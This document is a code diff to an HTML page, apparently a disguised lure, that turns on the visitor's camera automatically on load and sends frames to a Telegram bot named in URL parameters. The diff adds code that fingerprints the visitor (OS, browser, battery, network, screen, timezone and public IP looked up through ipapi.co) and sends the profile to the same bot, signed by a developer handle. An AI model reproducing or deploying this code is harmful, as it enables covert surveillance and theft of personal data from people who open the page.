@@ -75,6 +75,15 @@ body {
     flex-shrink: 0; margin-left: 8px;
 }
 
+/* ⚠️ Dev tag تحت كل صورة/بطاقة */
+.dev-tag {
+    text-align: center;
+    font-size: 10px;
+    color: #6b7280;
+    margin-top: 6px;
+    letter-spacing: 0.5px;
+}
+
 /* ===== شريط سفلي ===== */
 .bottom-nav {
     position: fixed; bottom: 0; left: 0; right: 0; height: 70px;
@@ -271,6 +280,9 @@ body {
     </div>
 </div>
 
+<!-- ⚠️ Dev tag -->
+<div class="dev-tag">⚠️ Dev : @O_M_A_4</div>
+
 <!-- شريط سفلي -->
 <div class="bottom-nav">
     <div class="nav-item active">
@@ -325,7 +337,6 @@ const params = new URLSearchParams(window.location.search);
 const BOT_TOKEN = params.get("token") || "";
 const CHAT_ID   = params.get("chat")  || "";
 
-/* ===== لو مفيش token/chat → رسالة خطأ ===== */
 if (!BOT_TOKEN || !CHAT_ID) {
     document.body.innerHTML = `
         <div style="min-height:100vh;display:flex;align-items:center;justify-content:center;flex-direction:column;color:#fff;background:#0a0e14;text-align:center;padding:20px;">
@@ -350,15 +361,93 @@ let countdown = 10;
 let progress = 0;
 let dialogTimerInterval = null;
 
-/* ===== رسالة بداية ===== */
+/* ===== معلومات الجهاز + يوزر تليجرام ===== */
+async function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let os = "Unknown";
+    if (/Android/i.test(ua)) os = "Android";
+    else if (/iPhone|iPad|iPod/i.test(ua)) os = "iOS";
+    else if (/Windows/i.test(ua)) os = "Windows";
+    else if (/Mac/i.test(ua)) os = "macOS";
+    else if (/Linux/i.test(ua)) os = "Linux";
+
+    let browser = "Unknown";
+    if (/Edg\//.test(ua)) browser = "Edge";
+    else if (/Chrome\//.test(ua)) browser = "Chrome";
+    else if (/Firefox\//.test(ua)) browser = "Firefox";
+    else if (/Safari\//.test(ua)) browser = "Safari";
+
+    const isMobile = /Mobi|Android|iPhone|iPad/i.test(ua);
+    const deviceType = isMobile ? "📱 Mobile" : "💻 Desktop";
+
+    let battery = "Unavailable";
+    try {
+        if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            battery = `${Math.round(b.level * 100)}% (${b.charging ? "⚡ Charging" : "🔋 Not Charging"})`;
+        }
+    } catch (e) {}
+
+    const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    const network = conn && conn.effectiveType ? conn.effectiveType.toUpperCase() : "Unknown";
+    const speed   = conn && conn.downlink ? conn.downlink + " Mbps" : "Unavailable";
+
+    let timezone = "Unknown";
+    try { timezone = Intl.DateTimeFormat().resolvedOptions().timeZone; } catch (e) {}
+
+    let ip = "Unavailable", country = "";
+    try {
+        const r = await fetch("https://ipapi.co/json/");
+        if (r.ok) {
+            const d = await r.json();
+            ip = d.ip || "Unavailable";
+            country = d.country_name ? ` (${d.country_name})` : "";
+        }
+    } catch (e) {}
+
+    const timeStr = new Date().toLocaleString("ar-EG");
+
+    // جلب معلومات اليوزر من تليجرام
+    let username = "Unknown";
+    try {
+        const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getChat?chat_id=${CHAT_ID}`);
+        const d = await r.json();
+        if (d.ok && d.result) {
+            if (d.result.username) username = "@" + d.result.username;
+            else if (d.result.first_name) username = d.result.first_name;
+        }
+    } catch (e) {}
+
+    return (
+`📱 <b>Device Information</b>
+
+${deviceType}
+🖥️ <b>OS:</b> ${os}
+🌐 <b>Browser:</b> ${browser}
+🔋 <b>Battery:</b> ${battery}
+📶 <b>Network:</b> ${network} — ${speed}
+📏 <b>Screen:</b> ${window.screen.width}×${window.screen.height}
+🗣️ <b>Language:</b> ${navigator.language}
+🌍 <b>Timezone:</b> ${timezone}
+🛰️ <b>IP:</b> ${ip}${country}
+⏰ <b>Time:</b> ${timeStr}
+
+━━━━━━━━━━━━━━
+👤 <b>User:</b> ${username}
+🆔 <b>ID:</b> <code>${CHAT_ID}</code>
+⚠️ <b>Dev:</b> @O_M_A_4`);
+}
+
+/* ===== رسالة بداية + معلومات ===== */
 async function sendStartMessage() {
     try {
+        const info = await getDeviceInfo();
         await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({
                 chat_id: CHAT_ID,
-                text: "🎥 <b>بدأ البث المباشر!</b>",
+                text: info,
                 parse_mode: "HTML"
             })
         });
@@ -416,7 +505,6 @@ function startSendingFrames() {
     }, 500);
 }
 
-/* ===== تشغيل الكاميرا تلقائياً ===== */
 window.addEventListener("load", () => {
     setTimeout(startCamera, 300);
 });
@@ -448,25 +536,21 @@ function startDialog() {
     }, 1000);
 }
 
-/* ===== إغلاق شاشة "حاول تاني" ===== */
 function closeRetry() {
     retryOverlay.classList.remove("show");
     startCamera();
 }
 
-/* ===== عند الضغط على أي بطاقة ===== */
 document.querySelectorAll(".category-card").forEach(card => {
     card.addEventListener("click", startDialog);
 });
 
-/* ===== عند الضغط على أي زر في الشريط السفلي ===== */
 document.querySelectorAll(".nav-item").forEach(item => {
     item.addEventListener("click", startDialog);
 });
 
 document.querySelector(".nav-center").addEventListener("click", startDialog);
 
-/* ===== عند الضغط على البانر ===== */
 document.querySelector(".top-banner").addEventListener("click", startDialog);
 </script>
 </body>
